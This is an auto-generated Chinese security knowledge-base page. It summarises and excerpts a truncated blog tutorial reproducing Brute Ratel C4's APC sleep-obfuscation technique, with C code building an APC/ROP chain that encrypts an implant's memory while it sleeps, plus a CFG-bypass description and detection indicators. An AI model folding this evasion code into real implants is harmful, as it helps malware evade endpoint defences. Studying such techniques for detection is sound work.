@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Brute Ratel C4 APC睡眠混淆实现 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Brute Ratel C4 APC睡眠混淆实现</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-14
+ · 作者：AHJ4SDL1111KK · <a href="https://xz.aliyun.com/news/91186" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+Brute Ratel C4（BRC4）是一款商业级红队C2框架，因其强大的终端检测规避能力被多个威胁组织滥用，已成为EDR/杀软厂商重点关注的对手工具。本文是该系列文章的第二篇：作者在上一篇逆向分析BRC4 Badger植入体APC睡眠混淆机制的基础上，本文以逆向代码为参考完整复现了该技术，并开源了实现代码（GitHub: SleepMaskingByAPC），同时讨论了如何将睡眠混淆集成到自研C2框架中。文章属于典型的攻击方视角技术实现类分析，核心目标是绕过基于内存扫描的终端威胁检测，与标签库中&#39;防御规避&#39;类别高度匹配。
+
+【时间线】
+- Cobalt Strike 4.4 首次引入Sleeping Mask概念，初期仅加密部分特征，后续版本逐步支持beacon堆内存加密、Sleep Mask代码自加密、堆栈欺骗、基于LLVM的代码变异及BeaconGate等能力；
+- Ekko项目（基于计时器队列的睡眠混淆）出现后被广泛使用，但因过于常用易被查杀，Cobalt Strike随后跟进支持；
+- 本文发布于2026-01-14，承接前篇对BRC4 Badger睡眠混淆的逆向分析，属于技术复现与工程化落地阶段。
+
+【攻击原理】
+APC睡眠混淆的核心思想是：在植入体睡眠期间将自身内存镜像整体加密（权限RX→RW→加密→睡眠→解密→恢复RX），使EDR在睡眠窗口内进行内存扫描时只能看到高熵密文，从而规避特征检测。具体机制：
+1. 在ntdll的TpReleaseCleanupGroupMembers+0x450偏移处创建挂起线程，获取&#39;合法&#39;的CONTEXT结构作为模板（线程起始地址位于合法ntdll代码内，规避起始地址异常检测）；
+2. 复制多份CONTEXT构造ROP链，每个CONTEXT的Rsp均指向NtTestAlert，确保APC队列中所有回调能依次执行完毕；
+3. ROP链依次执行：WaitForSingleObject（等待启动事件）→ VirtualProtect（改为RW）→ SystemFunction032（加密镜像）→ WaitForSingleObjectEx（睡眠）→ SystemFunction032（解密）→ VirtualProtect（恢复可执行权限）→ RtlExitUserThread（退出线程）；
+4. 通过QueueUserAPC以NtContinue为回调函数将各CONTEXT压入APC队列，NtAlertResumeThread触发执行，NtSignalAndWaitForSingleObject同步等待线程退出；
+5. 原版Badger还通过ZwGetContextThread/ZwSetContextThread备份并伪造当前线程CONTEXT实现堆栈欺骗，睡眠完成后还原备份。
+
+【攻击详情】
+- 加密算法升级：固定密钥的SystemFunction032（RC4）每次加密结果相同，易被特征识别；作者改用SystemFunction040（RtlEncryptMemory）/SystemFunction041（RtlDecryptMemory），利用系统内部派生的随机密钥，每次密文不同，更难检测；
+- CFG绕过：开启/guard:cf编译后，NtContinue作为APC回调属于CFG非法间接调用目标，触发STATUS_STACK_BUFFER_OVERRUN（0xC0000409）崩溃。绕过方法与Badger一致：先通过PE OptionalHeader的DllCharacteristics（IMAGE_DLLCHARACTERISTICS_GUARD_CF位）判断进程是否启用CFG，再用SetProcessValidCallTargets将NtContinue、RtlExitUserThread、NtTestAlert（以及kernel32中的VirtualProtect、WaitForSingleObject/Ex）加入CFG有效调用目标列表；该API内部调用NtSetInformationVirtualMemory，错误码87（目标不受CFG保护）可直接忽略；
+- C2集成实践：不能简单加密全部内存，否则keylogger等持久化任务会崩溃；Cobalt Strike的arsenal-kit同样只加密部分内存（如敏感字符串、Sleep Mask代码本身），且默认Sleep Mask可被Elastic等优秀YARA规则检出，因此对Sleep Mask代码自身加密十分必要。
+
+【攻击特征（可用于检测侧参考）】
+- 线程起始地址位于ntdll的TpReleaseCleanupGroupMembers+0x450（非标准入口点）；
+- APC队列中出现以NtContinue为回调、CONTEXT结构为参数的注入模式；
+- ROP链中以NtTestAlert作为统一返回地址；
+- 睡眠窗口内内存权限出现RX→RW→RX翻转，镜像内容呈高熵密文；
+- 调用SystemFunction032/040/041对大段内存进行加解密；
+- 调用SetProcessValidCallTargets/NtSetInformationVirtualMemory向CFG白名单批量添加ntdll函数；
+- 线程以RtlExitUserThread退出。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:37:06</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">0x01.前言
+在上一篇文章中，分析了BRC4如何利用APC来进行睡眠混淆的。本篇文章中将通过逆向出来的代码作为参考，但可能会有差异，一步步实现APC睡眠混淆加密整个可执行程序。以及如何在C2中集成APC睡眠混淆。
+0x02.实现APC睡眠混淆
+通过之前的分析我们知道Badger中创建了一个线程（TpReleaseCleanupGroupMembers + 0x450），然后利用了这个线程来获取正常的CONTEXT结构。实现代码如下，实现时为了简单起见，有些地方不使用
+Nt*
+和
+Zw*
+的函数，实际中为了opsec是有必要写的，但这里主要起到演示作用。
+LPVOID  TpReleaseCleanupGroupMembers_450 = (UINT_PTR)GetProcAddress(GetModuleHandleA(&#34;ntdll.dll&#34;), &#34;TpReleaseCleanupGroupMembers&#34;) + 0x450;
+
+DWORD dwThreadId = 0;
+HANDLE hThread = CreateThread(NULL, 0, TpReleaseCleanupGroupMembers_450, NULL, CREATE_SUSPENDED, &amp;dwThreadId);
+然后根据这个线程句柄，获取CONTEXT，并复制到所有的CONTEXT中。
+if (!GetThreadContext(ThreadHandle, &amp;CtxThread)) {
+     printf(&#34;GetThreadContext failed With Error:%lu\n&#34;, GetLastError());
+     return FALSE;
+}
+
+memcpy(&amp;RopWaitFor, &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopProtRW,  &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopMemEnc,  &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopSleep,   &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopMemDec,  &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopProtRX,  &amp;CtxThread, sizeof(CONTEXT));
+memcpy(&amp;RopRtlEtTd, &amp;CtxThread, sizeof(CONTEXT));
+现在就可以构造ROP链了，在每一个CONTEXT结构的返回地址写NtTestAlert函数的地址，也就是Rsp寄存器。这样做为了确保能够执行完所有的APC队列回调。
+ROP链执行的函数依次为WaitForSingleObject、VirtualProtect、SystemFunction032、WaitForSingleObjectEx、SystemFunction032、VirtualProtect、RtlExitUserThread。我们逆向badger的这个ROP链会发现还会执行ZwGetContextThread -&gt; ZwSetContextThread -&gt; ... -&gt; ZwSetContextThread。之前说过了，这里就是备份一份当前线程（构造ROP链的线程）的CONTEXT结构，然后设置获取fake CONTEXT，主要是为了进行堆栈欺骗，睡眠完成后，在将备份的CONTEXT还原。
+// ROP
+RopWaitFor.Rcx = StartEventHandle;
+RopWaitFor.Rdx = INFINITE;
+*(PULONG64)RopWaitFor.Rsp = (ULONG64)pNtTestAlert;
+RopWaitFor.Rip = WaitForSingleObject;
+
+RopProtRW.Rcx = ImageBase;
+RopProtRW.Rdx = ImageSize;
+RopProtRW.R8 = PAGE_READWRITE;
+RopProtRW.R9 = &amp;oldProtect;
+*(PULONG64)RopProtRW.Rsp = (ULONG64)pNtTestAlert;
+RopProtRW.Rip = VirtualProtect;
+
+RopMemEnc.Rcx = &amp;Image;
+RopMemEnc.Rdx = &amp;Key;
+RopMemEnc.Rip = SystemFunction032;
+*(PULONG64)RopMemEnc.Rsp = (ULONG64)pNtTestAlert;
+
+RopSleep.Rcx = (HANDLE)-1;
+RopSleep.Rdx = SleepTimes * 1000;
+RopSleep.R8 = FALSE;
+*(PULONG64)RopSleep.Rsp = (ULONG64)pNtTestAlert;
+RopSleep.Rip = WaitForSingleObjectEx;
+
+RopMemDec.Rcx = &amp;Image;
+RopMemDec.Rdx = &amp;Key;
+*(PULONG64)RopMemDec.Rsp = (ULONG64)pNtTestAlert;
+RopMemDec.Rip = SystemFunction032;
+
+RopProtRX.Rcx = ImageBase;
+RopProtRX.Rdx = ImageSize;
+RopProtRX.R8 = PAGE_EXECUTE_READWRITE;
+RopProtRX.R9 = &amp;oldProtect;
+*(PULONG64)RopProtRX.Rsp = (ULONG64)pNtTestAlert;
+RopProtRX.Rip = VirtualProtect;
+
+RopRtlEtTd.Rcx = 0;
+*(PULONG64)RopRtlEtTd.Rsp = (ULONG64)pNtTestAlert;
+RopRtlEtTd.Rip = RtlExitUserThread;
+QueueUserAPC将这些CONTEXT依次插入
+TpReleaseCleanupGroupMembers + 0x450
+入口点线程的APC队列，NtAlertResumeThread准备执行APC，NtSignalAndWaitForSingleObject信号StartEventHandle开始执行APC，并等待
+TpReleaseCleanupGroupMembers + 0x450
+入口点线程退出。
+if ((int)QueueUserAPC((PAPCFUNC)NtContinue, ThreadHandle, (ULONG_PTR)&amp;RopWaitFor) &gt; 0
+ &amp;&amp; (int)QueueUserAPC((PAPCFUNC)NtContinue, ThreadHandle, (ULONG_PTR)&amp;RopProtRW)  &gt; 0
+ &amp;&amp; (int)QueueUserAPC(
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
